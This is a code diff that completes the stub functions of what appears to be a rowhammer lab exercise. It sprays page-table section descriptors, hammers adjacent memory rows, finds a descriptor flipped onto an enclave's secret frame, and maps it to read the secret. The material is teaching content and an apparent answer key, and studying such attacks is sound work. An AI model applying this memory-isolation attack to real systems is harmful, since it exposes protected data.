@@ -17,12 +17,13 @@ static inline uint32_t stripe_of(uint32_t off) {
 
 // from 0-hammer
 static inline void hammer(volatile uint32_t *a, volatile uint32_t *b) {
-    unimplemented();
+    *a = ~0;
+    *b = ~0;
 }
 
 // which physical section does a descriptor point at?
 static inline uint32_t desc_base_sec(uint32_t w) {
-    unimplemented();
+    return w >> 20;
 }
 
 // check if section <sec> one of the enclave's secret frames?
@@ -34,18 +35,33 @@ static int is_secret(uint32_t sec) {
 
 // has this sprayed descriptor been redirected onto a secret frame? (see README)
 static int redirects_to_secret(uint32_t w) {
-    unimplemented();
+    return desc_is_section(w) && is_secret(desc_base_sec(w));
 }
 
 // map a virtual address you own onto the physical section sec, then deref it
 static const char *probe_read(uint32_t sec) {
-    unimplemented();
+    live_map(PROBE_VA, SECTION_ADDR(sec), MEM_uncached, dom_kern);
+    return (const char *)PROBE_VA;
 }
 
 // spray the descriptors, hammer your own rows, and return the arena index of a
 // descriptor that got redirected onto a secret (0 = none this sweep)
 static unsigned spray_and_hunt(uint32_t *win) {
-    unimplemented();
+    for (unsigned i = 0; i < ARENA_WORDS; i++)
+        arena[i] = stripe_of(i * 4);
+    dsb();
+
+    const unsigned ws = ROW_STRIDE / 4;
+    for (unsigned r = 2; r + 1 < ARENA_WORDS / ws; r += 2)
+        for (unsigned i = 0; i < ITERS; i++)
+            hammer(&arena[(r - 1) * ws], &arena[(r + 1) * ws]);
+
+    dsb();
+    for (unsigned i = 0; i < ARENA_WORDS; i++)
+        if (redirects_to_secret(arena[i])) {
+            *win = arena[i];
+            return i;
+        }
     return 0;
 }
 
